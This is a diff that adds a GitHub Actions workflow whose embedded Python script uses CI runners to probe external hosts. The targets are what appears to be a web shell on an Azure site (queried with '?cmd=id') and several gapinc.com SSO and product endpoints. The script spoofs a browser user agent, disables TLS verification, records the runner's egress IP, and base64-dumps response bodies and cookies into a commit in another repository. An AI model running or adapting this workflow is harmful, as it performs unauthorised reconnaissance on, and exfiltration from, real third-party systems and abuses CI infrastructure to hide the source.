@@ -1,0 +1,78 @@
+name: vantage-dump
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+concurrency:
+  group: vantage-dump
+  cancel-in-progress: true
+jobs:
+  dump:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: body-dump
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, time, datetime, socket, ssl, hashlib
+          import urllib.request, urllib.error, urllib.parse
+          REPO="s-plat-pipfoo-bronga/hello-world"; BR="master"; OUT="i158587"
+          TOK=os.environ.get("GH_TOKEN") or ""
+          RID=os.environ.get("GITHUB_RUN_ID","manual")
+          UA={"User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"}
+          HOSTS=[("m389egress-root","https://m389egress1796881.azurewebsites.net/"),
+                 ("m389egress-cmdid","https://m389egress1796881.azurewebsites.net/?cmd=id"),
+                 ("dpcbom-sso","https://dpcbomautomation.gapinc.com/api/sso-login"),
+                 ("gloss-root","https://gloss.gapinc.com/"),
+                 ("plmprod-root","https://plmprod.gapinc.com/"),
+                 ("plmstagefastdownload","https://plmstagefastdownload.gapinc.com/")]
+          def utc(): return datetime.datetime.now(datetime.timezone.utc).strftime("%Y-%m-%dT%H:%M:%SZ")
+          def gh(url, method="GET", data=None):
+              h={"Authorization":"token "+TOK,"User-Agent":"vantage-dump"}
+              if data is not None: h["Content-Type"]="application/json"
+              r=urllib.request.Request(url,data=data,method=method,headers=h)
+              try:
+                  with urllib.request.urlopen(r,timeout=40) as x: return x.status,x.read().decode("utf-8","replace")
+              except urllib.error.HTTPError as e:
+                  try: b=e.read().decode("utf-8","replace")
+                  except Exception: b=""
+                  return e.code,b
+              except Exception as e: return 0,str(e)
+          def put(path,text,msg):
+              payload={"message":msg,"content":base64.b64encode(text.encode()).decode(),"branch":BR}
+              st,b=gh("https://api.github.com/repos/%s/contents/%s?ref=%s"%(REPO,path,BR))
+              if st==200:
+                  try: payload["sha"]=json.loads(b)["sha"]
+                  except Exception: pass
+              st2,b2=gh("https://api.github.com/repos/%s/contents/%s"%(REPO,path),"PUT",json.dumps(payload).encode())
+              return st2 in (200,201), st2, b2[:160]
+          ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+          def fetch(url):
+              req=urllib.request.Request(url,headers=UA)
+              try:
+                  r=urllib.request.urlopen(req,timeout=8,context=ctx); return r.status,r.read(400000),dict(r.headers),""
+              except urllib.error.HTTPError as e:
+                  try: b=e.read(300000)
+                  except Exception: b=b""
+                  return e.code,b,dict(e.headers or {}),""
+              except Exception as e: return 0,b"",{},type(e).__name__+":"+str(e)[:120]
+          try: eip=urllib.request.urlopen("https://api.ipify.org",timeout=10).read().decode().strip()
+          except Exception: eip="?"
+          out=["=== DUMP run=%s egress=%s at=%s"%(RID,eip,utc())]
+          for name,url in HOSTS:
+              host=urllib.parse.urlsplit(url).hostname
+              try: ip=",".join(sorted({a[4][0] for a in socket.getaddrinfo(host,443,socket.AF_INET)}))
+              except Exception: ip="?"
+              st,body,hdrs,err=fetch(url)
+              sha=hashlib.sha256(body).hexdigest()[:12]
+              head=body[:400].decode("utf-8","replace").replace("\n"," ").replace("\r"," ")
+              out.append("--- %s url=%s ip=%s status=%s len=%d sha=%s err=%s hdrs=%s\nPREFIX[:400]=%s\nB64=%s"%(
+                 name,url,ip,st,len(body),sha,err,
+                 json.dumps({k:v for k,v in hdrs.items() if k.lower() in ("server","location","content-type","x-azure-ref","x-ms-forbidden-ip","www-authenticate","set-cookie")},ensure_ascii=False)[:600],
+                 head, base64.b64encode(body[:30000]).decode()))
+          txt="\n".join(out)+"\n"
+          ok,st,b=put(OUT+"/VANTAGE-DUMP-%s.log"%RID,txt,"vantage-dump "+RID)
+          print("put",ok,st,b)
+          PY
